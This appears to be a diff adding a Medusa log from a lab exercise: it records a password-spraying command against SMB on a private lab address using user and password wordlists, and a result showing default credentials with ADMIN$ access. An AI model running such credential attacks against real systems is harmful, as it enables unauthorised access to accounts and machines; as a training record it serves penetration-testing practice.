@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-19 12:23:31)
+# medusa -h 192.168.56.101 -n 445 -U wordlists/smb_user.txt -P wordlists/senhas_sprayu.txt -M smbnt -t 2 -O resultados/smb_spray.txt 
+2026-12-19 12:23:31 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+# Medusa has finished (2026-12-19 12:23:31).
